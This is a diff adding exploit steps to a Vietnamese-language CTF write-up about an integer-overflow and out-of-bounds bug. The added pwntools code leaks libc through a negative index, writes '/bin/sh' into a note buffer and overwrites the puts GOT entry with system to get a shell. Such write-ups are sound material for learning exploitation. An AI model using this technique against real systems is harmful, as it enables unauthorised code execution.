@@ -37,6 +37,39 @@ _**-> Interger Overflow + Out of bounds**_
 
 - Đọc kĩ thì em thấy chỉ có option 4 là sử dụng hàm puts, với tham số là biến note. Vậy em có thể ghi vào biến note chuỗi `/bin/sh\0` rồi ghi đè đè GOT hàm puts thành hàm system, sau đó chọn option 4 để thực thi system.
 
+### Leak libc và tính libc base
+```
+p.sendlineafter(b'lua chon> ',b'2')
+p.sendlineafter(b'vi tri: ',b'-15')
+
+p.recvuntil(b'gia tri: ')
+
+libc_leak = int(p.recvline()[:-1],16)
+print(hex(libc_leak))
+libc.address = libc_leak - 0x60100
+```
+
+### Ghi biến note
+```
+p.sendlineafter(b'lua chon> ',b'3')
+p.sendlineafter(b'loi nhan: ',b'/bin/sh\0')
+```
+
+### Ghi đè GOT hàm puts và thực thi system
+```
+p.sendlineafter(b'lua chon> ',b'1')
+p.sendlineafter(b'vi tri: ', b'-16')
+print(hex(libc.sym['system']))
+p.sendlineafter(b'gia tri: ', hex(libc.sym['system']).encode())
+
+p.sendlineafter(b'lua chon> ',b'4')
+```
+
+
+
+
+
+
 
 
 
